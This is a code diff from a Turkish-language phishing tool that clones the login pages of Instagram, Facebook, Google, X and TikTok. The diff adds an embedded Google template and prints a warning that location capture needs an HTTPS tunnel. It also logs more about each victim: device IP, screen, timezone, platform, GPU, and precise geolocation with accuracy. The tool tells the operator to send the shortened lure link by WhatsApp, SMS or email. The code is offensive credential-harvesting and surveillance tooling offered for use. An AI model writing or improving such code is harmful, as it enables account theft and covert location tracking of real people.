@@ -27,8 +27,8 @@ MARKALAR = {
           "https://www.instagram.com/accounts/login/", "/accounts/login/"),
     "2": ("Facebook", "https://www.facebook.com",
           "https://m.facebook.com/login.php", "/login.php"),
-    "3": ("Google", "https://accounts.google.com",
-          "https://accounts.google.com/signin", "/signin"),
+    # Google: OAuth origin_mismatch veriyor → gömülü şablon (klon_url None)
+    "3": ("Google", "https://accounts.google.com", None, "/signin"),
     "4": ("X (Twitter)", "https://x.com",
           "https://x.com/i/flow/login", "/i/flow/login"),
     "5": ("TikTok", "https://www.tiktok.com",
@@ -120,6 +120,9 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
             paylas = phishing.kisalt(url)
 
     console.print(f"\n  [bold #00e5ff]📎 GÖNDERİLECEK LİNK:[/] [bold]{paylas}[/]")
+    if not paylas.startswith("https://"):
+        console.print("  [bold #ffe600]⚠ HTTP link — tarayıcı KONUM vermez. "
+                      "Konum için [1] HTTPS tünel seç.[/]")
     console.print("  Linki WhatsApp/SMS/E-posta ile gönder. Ctrl+C ile durdur.\n")
     phishing.Yakalayici.yakalanan.clear()
     phishing.Yakalayici.ziyaretler.clear()
@@ -136,9 +139,13 @@ def _gomulu_calistir(console, marka, yonlendirme, klon_url=None, yol="/"):
                     satir = (f"  [bold #00e5ff]📱 CİHAZ[/] {c['ip']} | "
                              f"{c.get('ekran','?')} | {c.get('tz','?')} | "
                              f"{c.get('platform','?')}")
+                    if c.get("gpu"):
+                        satir += f" | {c['gpu'][:28]}"
                     if konum:
                         satir += (f" | [bold #00ff41]📍 {konum.get('lat')},"
-                                  f"{konum.get('lon')}[/]")
+                                  f"{konum.get('lon')} (±{konum.get('hassas','?')}m)[/]")
+                    elif c.get("konum_hata"):
+                        satir += f" | [yellow]📍 yok: {c['konum_hata'][:30]}[/]"
                     console.print(satir)
                 phishing.Yakalayici.cihazlar.clear()
                 for k in list(phishing.Yakalayici.yakalanan):
